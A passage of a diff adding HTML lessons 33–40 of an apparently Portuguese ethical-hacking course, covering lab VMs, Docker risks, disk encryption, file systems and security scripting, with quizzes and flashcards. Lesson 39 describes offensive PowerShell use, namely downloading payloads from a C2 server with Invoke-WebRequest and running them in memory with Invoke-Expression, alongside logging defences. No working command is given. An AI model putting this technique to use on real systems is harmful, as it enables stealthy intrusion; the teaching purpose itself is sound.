+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Bootkit</div><div class="back"><em>Malware</em> que infecta o processo de inicialização do sistema (antes do SO carregar).</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Secure Boot</div><div class="back">Recurso da UEFI que valida criptograficamente o carregador de <em>boot</em> e o Kernel.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">UEFI</div><div class="back"><em>Unified Extensible Firmware Interface</em>; o sucessor moderno e mais seguro da BIOS.</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(32)">← Aula Anterior</button>
+                    <button onclick="showLesson(34)">Próxima Aula →</button>
+                </div>
+            </div>
+
+            <div id="lesson-34" class="lesson-content">
+                <h2>💻 Aula 34/200: VirtualBox e VMWare para Laboratórios</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno aprenderá a configurar um ambiente de laboratório seguro e isolado (sandboxing) usando máquinas virtuais (VMs) com VirtualBox ou VMWare, essenciais para a prática ética de hacking.</p>
+                </section>
+                <section id="content-34">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p>O <strong>Laboratório de Hacking Ético</strong> deve ser um ambiente seguro para praticar. <strong>Máquinas Virtuais (VMs)</strong> são a tecnologia ideal para <strong>isolamento (Sandboxing)</strong>.</p>
+
+                    <h4>1. O Conceito de Máquina Virtual (VM)</h4>
+                    <ul>
+                        <li><strong>VM:</strong> Ambiente de computador completo que roda em cima de um sistema operacional hospedeiro.</li>
+                        <li><strong>Vantagem:</strong> Permite que o aluno instale sistemas "alvos" vulneráveis e sistemas de ataque (Kali Linux) <strong>sem risco</strong> de infectar seu computador principal.</li>
+                    </ul>
+
+                    <h4>2. Ferramentas de Virtualização</h4>
+                    <ul>
+                        <li><strong>VirtualBox (Oracle):</strong> Gratuita e de código aberto.</li>
+                        <li><strong>VMWare Workstation/Player:</strong> Desempenho superior.</li>
+                        <li><strong>Hyper-V (Microsoft):</strong> Solução nativa do Windows.</li>
+                    </ul>
+
+                    <h4>3. Configuração de Rede Segura (Hardening do Laboratório)</h4>
+                    <table>
+                        <thead>
+                            <tr><th>Modo de Rede</th><th>Uso</th><th>Segurança</th></tr>
+                        </thead>
+                        <tbody>
+                            <tr><td><strong>NAT</strong></td><td>A VM usa o IP do <em>Host</em> para acessar a internet.</td><td>O <em>Host</em> não pode ser acessado *pela* VM.</td></tr>
+                            <tr><td><strong>Rede Interna</strong></td><td>As VMs se comunicam <strong>somente entre si</strong>.</td><td><strong>Ideal para ataques internos isolados (Sandboxing).</strong></td></tr>
+                            <tr><td><strong>Rede Somente Host</strong></td><td>VMs comunicam-se entre si e com o <em>Host</em>, mas <strong>não</strong> com a rede externa.</td><td>Bom para testes que exigem comunicação com o <em>Host</em>.</td></tr>
+                        </tbody>
+                    </table>
+                </section>
+                <section id="quiz-34">
+                    <h3>🧠 Quiz da Aula 34</h3>
+                    <div id="quiz-container-34" class="quiz-container">
+                        <div class="question" data-question-id="Q34-Q1">
+                            <p><strong>Q1:</strong> Qual modo de rede em VMs é o mais seguro para simular um ataque interno, pois as máquinas virtuais se comunicam <strong>somente entre si</strong>?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q34-Q1', 'A')">A) NAT</button>
+                                <button onclick="checkAnswer('Q34-Q1', 'B')">B) Rede Interna (Internal Network)</button>
+                                <button onclick="checkAnswer('Q34-Q1', 'C')">C) Bridge</button>
+                                <button onclick="checkAnswer('Q34-Q1', 'D')">D) Host-Only</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q34-Q2">
+                            <p><strong>Q2:</strong> Qual é a principal vantagem de usar Máquinas Virtuais (VMs) para a prática de <em>Ethical Hacking</em>?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q34-Q2', 'A')">A) Ter acesso a hardware mais rápido</button>
+                                <button onclick="checkAnswer('Q34-Q2', 'B')">B) Isolar (sandboxing) o ambiente de ataque do sistema principal</button>
+                                <button onclick="checkAnswer('Q34-Q2', 'C')">C) Reduzir o uso de memória</button>
+                                <button onclick="checkAnswer('Q34-Q2', 'D')">D) Aumentar o consumo de CPU</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q34-Q3">
+                            <p><strong>Q3:</strong> Qual termo descreve o processo de isolar um ambiente de ataque ou um <em>malware</em> para que ele não afete o sistema hospedeiro?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q34-Q3', 'A')">A) Hardening</button>
+                                <button onclick="checkAnswer('Q34-Q3', 'B')">B) Pivoting</button>
+                                <button onclick="checkAnswer('Q34-Q3', 'C')">C) Wormability</button>
+                                <button onclick="checkAnswer('Q34-Q3', 'D')">D) Sandboxing</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                    </div>
+                </section>
+                <section id="flashcards-34">
+                    <h3>🃏 Flashcards da Aula 34</h3>
+                    <div id="flashcard-container-34" class="flashcard-container">
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">VM</div><div class="back"><em>Máquina Virtual</em>; ambiente de computador isolado que roda dentro de outro SO.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Sandboxing</div><div class="back">Técnica de isolamento para executar códigos ou sistemas potencialmente perigosos com segurança.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Rede Bridge</div><div class="back">Modo de rede que conecta a VM diretamente à rede física (evitar com alvos vulneráveis).</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(33)">← Aula Anterior</button>
+                    <button onclick="showLesson(35)">Próxima Aula →</button>
+                </div>
+            </div>
+
+            <div id="lesson-35" class="lesson-content">
+                <h2>💻 Aula 35/200: Contêineres e Docker – Riscos de Segurança</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno entenderá o que são contêineres e Docker, como eles se diferenciam das VMs, e quais são os novos riscos de segurança introduzidos por essa tecnologia de virtualização leve.</p>
+                </section>
+                <section id="content-35">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p>Contêineres (como Docker) são virtualizações leves que compartilham o <strong>Kernel do SO Host</strong>, sendo mais rápidos, mas com isolamento mais fraco.</p>
+
+                    <h4>1. Contêineres vs. Máquinas Virtuais (VMs)</h4>
+                    <table>
+                        <thead>
+                            <tr><th>Recurso</th><th>Máquina Virtual (VM)</th><th>Contêiner (Docker)</th></tr>
+                        </thead>
+                        <tbody>
+                            <tr><td><strong>Kernel</strong></td><td>Tem seu próprio Kernel.</td><td><strong>Compartilha</strong> o Kernel do SO Host.</td></tr>
+                            <tr><td><strong>Isolamento</strong></td><td>Forte (Virtualização de Hardware).</td><td>Leve (Isolamento via Namespaces/cgroups).</td></tr>
+                        </tbody>
+                    </table>
+
+                    <h4>2. Riscos de Segurança do Docker</h4>
+                    <table>
+                        <thead>
+                            <tr><th>Risco</th><th>Descrição</th><th>Mitigação (Hardening)</th></tr>
+                        </thead>
+                        <tbody>
+                            <tr><td><strong>Privilégio do Kernel Compartilhado</strong></td><td>Uma falha no Kernel compromete todos os contêineres e o Host.</td><td><strong>Selinux/AppArmor</strong> ou Modo Rootless.</td></tr>
+                            <tr><td><strong>Contêineres com Root</strong></td><td>Muitos rodam com `root` (admin) dentro do contêiner.</td><td>Usar <strong>Rootless Mode</strong> (mapear o `root` para um usuário não privilegiado no Host).</td></tr>
+                            <tr><td><strong>Imagens Vulneráveis</strong></td><td>Contêineres baseados em código desatualizado.</td><td><strong>Scanning</strong> constante das imagens (Ex: Clair/Trivy).</td></tr>
+                        </tbody>
+                    </table>
+                </section>
+                <section id="quiz-35">
+                    <h3>🧠 Quiz da Aula 35</h3>
+                    <div id="quiz-container-35" class="quiz-container">
+                        <div class="question" data-question-id="Q35-Q1">
+                            <p><strong>Q1:</strong> Qual é a principal diferença arquitetônica entre Contêineres (Docker) e Máquinas Virtuais (VMs)?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q35-Q1', 'A')">A) VMs não usam o hardware</button>
+                                <button onclick="checkAnswer('Q35-Q1', 'B')">B) Contêineres compartilham o Kernel do SO Host</button>
+                                <button onclick="checkAnswer('Q35-Q1', 'C')">C) VMs são mais leves</button>
+                                <button onclick="checkAnswer('Q35-Q1', 'D')">D) Contêineres usam a BIOS</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q35-Q2">
+                            <p><strong>Q2:</strong> Qual é um risco de segurança crítico associado ao fato de que muitos contêineres rodam com privilégios de `root` por padrão?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q35-Q2', 'A')">A) O risco de lentidão</button>
+                                <button onclick="checkAnswer('Q35-Q2', 'B')">B) A dificuldade de fazer backup</button>
+                                <button onclick="checkAnswer('Q35-Q2', 'C')">C) O atacante pode comprometer o Kernel e todos os contêineres</button>
+                                <button onclick="checkAnswer('Q35-Q2', 'D')">D) O Host não conseguirá se comunicar com a internet</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q35-Q3">
+                            <p><strong>Q3:</strong> Qual técnica de Hardening é recomendada para mitigar o risco de contêineres rodando como `root`?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q35-Q3', 'A')">A) Usar o modo Bridge</button>
+                                <button onclick="checkAnswer('Q35-Q3', 'B')">B) Desativar o Firewall</button>
+                                <button onclick="checkAnswer('Q35-Q3', 'C')">C) Usar User Namespaces ou Rootless Mode</button>
+                                <button onclick="checkAnswer('Q35-Q3', 'D')">D) Aumentar a memória RAM</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                    </div>
+                </section>
+                <section id="flashcards-35">
+                    <h3>🃏 Flashcards da Aula 35</h3>
+                    <div id="flashcard-container-35" class="flashcard-container">
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Docker</div><div class="back">Plataforma para desenvolver, distribuir e executar aplicações em contêineres.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Kernel Compartilhado</div><div class="back">Principal risco de segurança do contêiner; uma falha no Kernel afeta todos.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Rootless Mode</div><div class="back">Técnica para rodar contêineres sem privilégios de <em>root</em> no Host (Hardening).</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(34)">← Aula Anterior</button>
+                    <button onclick="showLesson(36)">Próxima Aula →</button>
+                </div>
+            </div>
+
+            <div id="lesson-36" class="lesson-content">
+                <h2>💻 Aula 36/200: Criptografia de Disco (BitLocker, LUKS)</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno entenderá por que a criptografia de disco completo é essencial para a segurança de dados (Confidencialidade) e aprenderá a diferença entre as soluções de criptografia do Windows e do Linux.</p>
+                </section>
+                <section id="content-36">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p>A **Criptografia de Disco Completo (FDE)** é a única defesa contra a exposição total de dados em caso de roubo físico. Ela protege o pilar da <strong>Confidencialidade</strong>.</p>
+
+                    <h4>1. Criptografia no Windows: BitLocker</h4>
+                    <ul>
+                        <li><strong>BitLocker:</strong> Solução de FDE nativa da Microsoft.</li>
+                        <li><strong>Chave:</strong> Pode armazenar as chaves de criptografia no **TPM** (<em>Trusted Platform Module</em>), um chip de segurança na placa-mãe.</li>
+                        <li><strong>Segurança:</strong> Se o atacante tentar alterar o BIOS/UEFI, o BitLocker exige a chave de recuperação (protegido pelo TPM).</li>
+                    </ul>
+
+                    <h4>2. Criptografia no Linux: LUKS</h4>
+                    <ul>
+                        <li><strong>LUKS</strong> (<em>Linux Unified Key Setup</em>): O padrão de FDE para Linux.</li>
+                        <li><strong>Vantagem:</strong> Fornece um formato padrão que pode ser usado por diferentes distribuições. Criptografa a chave mestra, facilitando a troca de senha sem recriptografar todo o disco.</li>
+                    </ul>
+                    <p><strong>Conclusão:</strong> A FDE é um <strong>controle de segurança obrigatório</strong> em qualquer política de dados confidenciais.</p>
+                </section>
+                <section id="quiz-36">
+                    <h3>🧠 Quiz da Aula 36</h3>
+                    <div id="quiz-container-36" class="quiz-container">
+                        <div class="question" data-question-id="Q36-Q1">
+                            <p><strong>Q1:</strong> Qual pilar da Tríade CIA é o principal foco de proteção da Criptografia de Disco Completo (FDE)?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q36-Q1', 'A')">A) Integridade</button>
+                                <button onclick="checkAnswer('Q36-Q1', 'B')">B) Confidencialidade</button>
+                                <button onclick="checkAnswer('Q36-Q1', 'C')">C) Disponibilidade</button>
+                                <button onclick="checkAnswer('Q36-Q1', 'D')">D) Autenticidade</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q36-Q2">
+                            <p><strong>Q2:</strong> Qual é o nome do chip de <em>hardware</em> no Windows que pode ser usado para armazenar chaves do BitLocker e verificar a integridade da inicialização (<em>boot</em>)?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q36-Q2', 'A')">A) UEFI</button>
+                                <button onclick="checkAnswer('Q36-Q2', 'B')">B) BIOS</button>
+                                <button onclick="checkAnswer('Q36-Q2', 'C')">C) TPM (Trusted Platform Module)</button>
+                                <button onclick="checkAnswer('Q36-Q2', 'D')">D) HAL</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q36-Q3">
+                            <p><strong>Q3:</strong> Qual é a solução de Criptografia de Disco Completo mais usada e padronizada no sistema operacional Linux?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q36-Q3', 'A')">A) VeraCrypt</button>
+                                <button onclick="checkAnswer('Q36-Q3', 'B')">B) BitLocker</button>
+                                <button onclick="checkAnswer('Q36-Q3', 'C')">C) LUKS (Linux Unified Key Setup)</button>
+                                <button onclick="checkAnswer('Q36-Q3', 'D')">D) PGP</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                    </div>
+                </section>
+                <section id="flashcards-36">
+                    <h3>🃏 Flashcards da Aula 36</h3>
+                    <div id="flashcard-container-36" class="flashcard-container">
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">FDE</div><div class="back"><em>Full Disk Encryption</em>; criptografia de disco completo.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">BitLocker</div><div class="back">Solução de Criptografia de Disco nativa do Windows.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">TPM</div><div class="back"><em>Trusted Platform Module</em>; chip de hardware usado para armazenar chaves de criptografia.</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(35)">← Aula Anterior</button>
+                    <button onclick="showLesson(37)">Próxima Aula →</button>
+                </div>
+            </div>
+
+            <div id="lesson-37" class="lesson-content">
+                <h2>💻 Aula 37/200: Sistemas de Arquivos Seguros</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno analisará as características de segurança dos diferentes sistemas de arquivos (NTFS, EXT4, ZFS, BTRFS), compreendendo como eles contribuem ou prejudicam a integridade e resiliência dos dados.</p>
+                </section>
+                <section id="content-37">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p>O sistema de arquivos é crucial para a segurança, especialmente a <strong>Integridade</strong> dos dados.</p>
+
+                    <h4>1. NTFS (Windows) e EXT4 (Linux)</h4>
+                    <ul>
+                        <li><strong>NTFS:</strong> Suporte a <strong>ACLs</strong> e <strong>Journaling</strong>.</li>
+                        <li><strong>EXT4:</strong> Padrão Linux. Suporte a <strong>Journaling</strong>.</li>
+                        <li><strong>Journaling:</strong> Recurso que registra as alterações *antes* de aplicá-las, garantindo a **Integridade** básica em caso de falha.</li>
+                    </ul>
+
+                    <h4>2. Sistemas de Arquivos Modernos (ZFS e BTRFS)</h4>
+                    <p>Projetados para alta integridade e resiliência, ideais para servidores:</p>
+                    <ul>
+                        <li><strong>Checksums:</strong> Calculam e armazenam um *hash* para cada bloco de dado. Permitem a <strong>detecção e autocorreção</strong> (em caso de redundância), protegendo contra corrupção silenciosa (<strong>Integridade</strong>).</li>
+                        <li><strong>Snapshots:</strong> "Fotos" instantâneas de um sistema de arquivos. Essenciais para **Recuperação de Desastres** e para combater <strong>ransomware</strong> (Disponibilidade e Integridade).</li>
+                    </ul>
+                    <p>Para **integridade** e **disponibilidade** de dados em servidores, ZFS/BTRFS é uma estratégia de Hardening superior.</p>
+                </section>
+                <section id="quiz-37">
+                    <h3>🧠 Quiz da Aula 37</h3>
+                    <div id="quiz-container-37" class="quiz-container">
+                        <div class="question" data-question-id="Q37-Q1">
+                            <p><strong>Q1:</strong> Qual recurso do sistema de arquivos NTFS e EXT4 registra as alterações a serem feitas <em>antes</em> de aplicá-las, protegendo a integridade em caso de falha de energia?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q37-Q1', 'A')">A) ACL</button>
+                                <button onclick="checkAnswer('Q37-Q1', 'B')">B) Checksum</button>
+                                <button onclick="checkAnswer('Q37-Q1', 'C')">C) Journaling</button>
+                                <button onclick="checkAnswer('Q37-Q1', 'D')">D) Snapshot</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q37-Q2">
+                            <p><strong>Q2:</strong> Qual funcionalidade dos sistemas de arquivos ZFS e BTRFS permite detectar e corrigir a corrupção silenciosa de dados, protegendo o pilar da Integridade?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q37-Q2', 'A')">A) ACLs</button>
+                                <button onclick="checkAnswer('Q37-Q2', 'B')">B) Snapshots</button>
+                                <button onclick="checkAnswer('Q37-Q2', 'C')">C) Checksums</button>
+                                <button onclick="checkAnswer('Q37-Q2', 'D')">D) Hard Links</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q37-Q3">
+                            <p><strong>Q3:</strong> No contexto de um ataque de <em>ransomware</em>, qual recurso de segurança dos sistemas de arquivos modernos (ZFS/BTRFS) é mais útil para restaurar dados rapidamente?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q37-Q3', 'A')">A) Journaling</button>
+                                <button onclick="checkAnswer('Q37-Q3', 'B')">B) chown</button>
+                                <button onclick="checkAnswer('Q37-Q3', 'C')">C) Snapshots</button>
+                                <button onclick="checkAnswer('Q37-Q3', 'D')">D) BitLocker</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                    </div>
+                </section>
+                <section id="flashcards-37">
+                    <h3>🃏 Flashcards da Aula 37</h3>
+                    <div id="flashcard-container-37" class="flashcard-container">
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Journaling</div><div class="back">Recurso que garante a integridade dos dados durante falhas de sistema no NTFS e EXT4.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Checksums (ZFS/BTRFS)</div><div class="back"><em>Hash</em> armazenado para cada bloco de dados que permite a detecção de corrupção silenciosa.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Snapshots</div><div class="back">"Foto" instantânea de um sistema de arquivos, essencial para recuperação rápida de ransomware.</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(36)">← Aula Anterior</button>
+                    <button onclick="showLesson(38)">Próxima Aula →</button>
+                </div>
+            </div>
+
+            <div id="lesson-38" class="lesson-content">
+                <h2>💻 Aula 38/200: Automação de Segurança com Scripts</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno aprenderá por que a automação via scripts (Bash/PowerShell) é vital para a segurança moderna, tanto para o <em>Hardening</em> quanto para o <em>Blue Team</em> (monitoramento).</p>
+                </section>
+                <section id="content-38">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p>A segurança eficiente exige que tarefas repetitivas sejam automatizadas. Isso garante **consistência** e **escalabilidade**.</p>
+
+                    <h4>1. Por que Automatizar a Segurança?</h4>
+                    <ul>
+                        <li><strong>Hardening Consistente:</strong> Aplica as mesmas configurações de forma rápida e idêntica em todos os servidores.</li>
+                        <li><strong>Monitoramento Ativo:</strong> Scripts podem rodar a cada X minutos para verificar logs (`grep`) e disparar alertas automáticos.</li>
+                        <li><strong>Resposta Rápida:</strong> Scripts de resposta a incidentes (Ex: isolar um servidor via Firewall).</li>
+                    </ul>
+
+                    <h4>2. Automação no Linux: Shell Scripting (Bash)</h4>
+                    <ul>
+                        <li><strong>Bash:</strong> Perfeito para automação de tarefas do sistema operacional (SO).</li>
+                        <li><strong>Exemplo de Monitoramento:</strong> Uso de <code>grep</code> e <code>mail</code> para verificar logs de falha de login e enviar um alerta.</li>
+                    </ul>
+
+                    <h4>3. Automação no Windows: PowerShell</h4>
+                    <ul>
+                        <li><strong>PowerShell:</strong> A ferramenta de automação mais poderosa no Windows, capaz de gerenciar quase todos os aspectos do SO e Active Directory. (Foco ofensivo na próxima aula).</li>
+                        <li><strong>Estrutura:</strong> Baseado em <strong>Cmdlets</strong>.</li>
+                    </ul>
+                    <p>O domínio do *scripting* é o que separa um usuário de um operador de segurança.</p>
+                </section>
+                <section id="quiz-38">
+                    <h3>🧠 Quiz da Aula 38</h3>
+                    <div id="quiz-container-38" class="quiz-container">
+                        <div class="question" data-question-id="Q38-Q1">
+                            <p><strong>Q1:</strong> Qual é a principal vantagem de usar <em>scripts</em> para tarefas de <em>Hardening</em> em uma grande rede corporativa?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q38-Q1', 'A')">A) Apenas economiza tempo</button>
+                                <button onclick="checkAnswer('Q38-Q1', 'B')">B) Garante consistência e evita erros manuais em todos os sistemas</button>
+                                <button onclick="checkAnswer('Q38-Q1', 'C')">C) Aumenta o desempenho da CPU</button>
+                                <button onclick="checkAnswer('Q38-Q1', 'D')">D) Desativa a criptografia</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q38-Q2">
+                            <p><strong>Q2:</strong> Qual comando em um <em>script</em> Bash é frequentemente usado para enviar o conteúdo de um alerta de segurança por e-mail?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q38-Q2', 'A')">A) <code>sendmail</code></button>
+                                <button onclick="checkAnswer('Q38-Q2', 'B')">B) <code>ping</code></button>
+                                <button onclick="checkAnswer('Q38-Q2', 'C')">C) <code>mail</code></button>
+                                <button onclick="checkAnswer('Q38-Q2', 'D')">D) <code>echo</code></button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q38-Q3">
+                            <p><strong>Q3:</strong> Qual ferramenta de <em>scripting</em> é a mais poderosa para automação e gerenciamento de <em>quase todos</em> os aspectos de segurança em um ambiente Windows e Active Directory?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q38-Q3', 'A')">A) Batch</button>
+                                <button onclick="checkAnswer('Q38-Q3', 'B')">B) VBScript</button>
+                                <button onclick="checkAnswer('Q38-Q3', 'C')">C) PowerShell</button>
+                                <button onclick="checkAnswer('Q38-Q3', 'D')">D) Python</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                    </div>
+                </section>
+                <section id="flashcards-38">
+                    <h3>🃏 Flashcards da Aula 38</h3>
+                    <div id="flashcard-container-38" class="flashcard-container">
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Automação (Segurança)</div><div class="back">Uso de <em>scripts</em> (Bash/PowerShell) para Hardening, monitoramento e resposta a incidentes.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Bash</div><div class="back">O <em>Shell</em> de linha de comando mais comum no Linux, excelente para <em>scripting</em> de tarefas do SO.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Monitoramento Ativo</div><div class="back">Uso de <em>scripts</em> para verificar logs e recursos do sistema em tempo real e disparar alertas.</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(37)">← Aula Anterior</button>
+                    <button onclick="showLesson(39)">Próxima Aula →</button>
+                </div>
+            </div>
+
+            <div id="lesson-39" class="lesson-content">
+                <h2>💻 Aula 39/200: PowerShell para Segurança Ofensiva</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno explorará o <strong>PowerShell</strong> não apenas como uma ferramenta de administração, mas como uma poderosa linguagem para ataques (<em>Red Team</em>), entendendo por que ele é preferido por atacantes.</p>
+                </section>
+                <section id="content-39">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p>O PowerShell é uma ferramenta de ataque nativa (<strong>LOLBIN</strong> - <em>Living Off the Land Binaries</em>), presente em todos os Windows modernos, tornando-o um vetor de ataque furtivo.</p>
+
+                    <h4>1. Por que o PowerShell é o Queridinho dos Atacantes?</h4>
+                    <ul>
+                        <li><strong>Presente em Todos os Lugares (LOLBIN):</strong> Não precisa baixar *malware*, usa a ferramenta nativa, dificultando a detecção.</li>
+                        <li><strong>Execução na Memória:</strong> Permite que *scripts* sejam executados **diretamente na memória**, ignorando varreduras de disco.</li>
+                    </ul>
+
+                    <h4>2. Comandos Ofensivos Chave (Cmdlets)</h4>
+                    <table>
+                        <thead>
+                            <tr><th>Cmdlet</th><th>Uso Ofensivo</th></tr>
+                        </thead>
+                        <tbody>
+                            <tr><td><strong><code>Invoke-WebRequest</code></strong></td><td>Baixar *payloads* ou *scripts* de um servidor de Comando e Controle (C2).</td></tr>
+                            <tr><td><strong><code>Invoke-Expression</code> (IEX)</strong></td><td>Executar *scripts* baixados diretamente na memória (Execução Furtiva).</td></tr>
+                            <tr><td><strong><code>Get-ADUser</code></strong></td><td>Coletar informações de usuários e credenciais (em um Domínio).</td></tr>
+                        </tbody>
+                    </table>
+
+                    <h4>3. Medidas de Hardening e Detecção</h4>
+                    <p>O <em>Blue Team</em> combate com:</p>
+                    <ul>
+                        <li><strong>Transcrição:</strong> Forçar o registro (logging) de **todos** os comandos PowerShell executados no sistema (via GPO).</li>
+                        <li><strong>Script Block Logging:</strong> Registrar o conteúdo completo dos blocos de *script* executados.</li>
+                        <li><strong>Constrained Language Mode:</strong> Limitar as funcionalidades do PowerShell.</li>
+                    </ul>
+                </section>
+                <section id="quiz-39">
+                    <h3>🧠 Quiz da Aula 39</h3>
+                    <div id="quiz-container-39" class="quiz-container">
+                        <div class="question" data-question-id="Q39-Q1">
+                            <p><strong>Q1:</strong> Por que o PowerShell é considerado uma ferramenta LOLBIN no contexto de ataques?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q39-Q1', 'A')">A) Porque é um software de código aberto</button>
+                                <button onclick="checkAnswer('Q39-Q1', 'B')">B) Porque já está presente no sistema (Living Off the Land) e não precisa ser baixado</button>
+                                <button onclick="checkAnswer('Q39-Q1', 'C')">C) Porque só pode rodar em modo Root</button>
+                                <button onclick="checkAnswer('Q39-Q1', 'D')">D) Porque é muito lento</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q39-Q2">
+                            <p><strong>Q2:</strong> Qual medida de <em>Hardening</em> é essencial para o <em>Blue Team</em> rastrear ataques PowerShell, forçando o registro de <strong>todos</strong> os comandos executados?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q39-Q2', 'A')">A) BitLocker</button>
+                                <button onclick="checkAnswer('Q39-Q2', 'B')">B) Secure Boot</button>
+                                <button onclick="checkAnswer('Q39-Q2', 'C')">C) Transcrição e Script Block Logging</button>
+                                <button onclick="checkAnswer('Q39-Q2', 'D')">D) UAC</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q39-Q3">
+                            <p><strong>Q3:</strong> Qual <em>Cmdlet</em> perigoso do PowerShell é frequentemente usado por atacantes para executar um <em>script</em> malicioso diretamente na memória, sem salvá-lo em disco?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q39-Q3', 'A')">A) <code>Get-Process</code></button>
+                                <button onclick="checkAnswer('Q39-Q3', 'B')">B) <code>Invoke-WebRequest</code></button>
+                                <button onclick="checkAnswer('Q39-Q3', 'C')">C) <code>Invoke-Expression</code> (IEX)</button>
+                                <button onclick="checkAnswer('Q39-Q3', 'D')">D) <code>Disable-Firewall</code></button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                    </div>
+                </section>
+                <section id="flashcards-39">
+                    <h3>🃏 Flashcards da Aula 39</h3>
+                    <div id="flashcard-container-39" class="flashcard-container">
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">LOLBIN</div><div class="back"><em>Living Off the Land Binaries</em>; uso de ferramentas nativas do sistema para ataques.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">IEX (Invoke-Expression)</div><div class="back"><em>Cmdlet</em> usado para execução de código PowerShell diretamente na memória (furtivo).</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Transcrição (PowerShell)</div><div class="back">Recurso de segurança que registra todos os comandos executados para rastreio e auditoria.</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(38)">← Aula Anterior</button>
+                    <button onclick="showLesson(40)">Próxima Aula →</button>
+                </div>
+            </div>
+
+            <div id="lesson-40" class="lesson-content">
+                <h2>💻 Aula 40/200: Bash para Segurança Ofensiva</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno aprenderá como o <strong>Bash</strong> e suas ferramentas nativas podem ser combinadas para fins ofensivos (<em>Red Team</em>), focando em coleta de informações e comunicação de túnel.</p>
+                </section>
+                <section id="content-40">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p>O poder do Bash reside na capacidade de **combinar** comandos simples (<em>piping</em>) de maneiras poderosas.</p>
+
